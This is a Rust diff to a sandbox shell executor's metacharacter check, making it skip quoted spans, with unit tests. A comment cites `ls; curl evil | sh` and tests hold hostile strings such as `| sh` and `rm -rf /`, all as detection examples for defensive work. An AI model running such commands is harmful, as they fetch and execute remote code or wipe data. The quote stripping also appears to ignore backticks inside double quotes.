@@ -15,8 +15,37 @@ pub use executor::SandboxShellExecutor;
 /// 集合口径，两处互指防漂移）：`;` `|`（含 `||`）`&`（含 `&&`/后台执行）反引号
 /// `$()` 换行 `>` `<` 任一存在即复合/拼接/替换/重定向命令——白名单只对 head 命令
 /// 判定，元字符会连带执行规则作者未见过的第二段命令（如 `ls; curl evil | sh`）。
+///
+/// **引号感知**（真机流程测试修正）：引号内的字面段不计元字符——JS 单行解释器
+/// 命令（`node -e "r=>x"`/`python -c "a||b"`）的箭头函数与逻辑运算符并非 shell
+/// 重定向/拼接，朴素字符扫描误伤全部解释器抓取类命令（实测 node -e fetch 恒
+/// 停靠审批）。拼接/重定向只能发生在引号外（引号内是参数字面量），故先剥引号
+/// 段再扫描——`node -e "x" > f`（引号外重定向）依然命中，防御面不弱化。单/双
+/// 引号两态、无转义支持（引号内再含同类引号的病态命令按未闭合保守处理——
+/// 整串回退朴素扫描，宁误停不放行）。
 pub fn has_shell_metachar(cmd: &str) -> bool {
-    cmd.chars()
+    // 引号感知预处理：剥掉单/双引号字面段；未闭合引号 → 保守整串扫描
+    let mut stripped = String::with_capacity(cmd.len());
+    let mut quote: Option<char> = None;
+    for c in cmd.chars() {
+        match quote {
+            Some(q) => {
+                if c == q {
+                    quote = None; // 引号闭合
+                }
+                // 引号内字符全部剥除（含转义序列——保守不解析）
+            }
+            None => {
+                if c == '\'' || c == '"' {
+                    quote = Some(c);
+                } else {
+                    stripped.push(c);
+                }
+            }
+        }
+    }
+    let scan = if quote.is_some() { cmd } else { &stripped };
+    scan.chars()
         .any(|c| matches!(c, ';' | '|' | '&' | '`' | '\n' | '\r' | '>' | '<'))
         || cmd.contains("$(")
 }
@@ -150,6 +179,22 @@ mod tests {
         }
         assert!(!has_shell_metachar("git status -sb"));
         assert!(!has_shell_metachar("cargo test -- --nocapture"));
+    }
+
+    #[test]
+    fn has_shell_metachar_is_quote_aware() {
+        // 引号内字面段不计元字符（真机流程测试：node -e "r=>x" 箭头函数/逻辑符
+        // 被朴素扫描误判重定向——解释器抓取类命令恒停靠审批）
+        assert!(!has_shell_metachar(r#"node -e "fetch(r=>x).then(y=>y)""#));
+        assert!(!has_shell_metachar(r#"python -c "a||b and c!=d""#));
+        assert!(!has_shell_metachar(r#"node -e "console.log('a;b|c')""#));
+        // 引号外重定向/拼接依然命中（防御面不弱化）
+        assert!(has_shell_metachar(r#"node -e "x" > f"#));
+        assert!(has_shell_metachar(r#"node -e "x" | sh"#));
+        assert!(has_shell_metachar(r#"git log; node -e "x""#));
+        // 未闭合引号 → 保守整串扫描（宁误停不放行）
+        assert!(has_shell_metachar(r#"node -e "x; rm -rf /"#));
+        assert!(!has_shell_metachar(r#"node -e "fetch(x"#));
     }
 
     #[test]
